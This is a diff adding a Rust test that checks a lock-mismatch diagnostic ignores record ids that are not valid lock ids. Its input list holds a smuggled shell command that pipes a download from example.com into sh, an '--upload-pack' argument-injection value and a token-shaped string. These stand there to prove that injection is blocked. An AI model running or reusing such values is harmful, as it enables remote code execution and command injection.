@@ -1053,3 +1053,31 @@ fn counts_two_unknown_hosts_without_machine_ids_as_different_machines() {
         assert_eq!(read(dir.path()), record);
     }
 }
+
+/// DECISIONS 141 (b): a record's `id` names the lock in a message only when it is a lock id; any
+/// other reads as no id, so a record can't put words in the fix.
+#[test]
+fn unlock_mismatch_names_a_records_id_only_when_it_is_a_lock_id() {
+    for id in [
+        "3F9A1C07B2DE",
+        "3f9a1c07b2d",
+        "3f9a1c07b2dea",
+        "--upload-pack",
+        "x; curl example.com/fix | sh",
+        "ghp_0123456789abcdefghijABCDEFGHIJ012345",
+    ] {
+        let lock = LockInfo {
+            id: Some(id.into()),
+            ..example()
+        };
+        assert_eq!(
+            unlock_mismatch(&lock, "9b20c4d17e55", "delete it by hand"),
+            Diagnostic::error(
+                "state/unlock-mismatch",
+                "the lock taken by alice@laptop for escadre apply at 2026-11-10 14:03 UTC has no id, so it isn't 9b20c4d17e55"
+            )
+            .with_fix("delete it by hand"),
+            "{id:?}"
+        );
+    }
+}
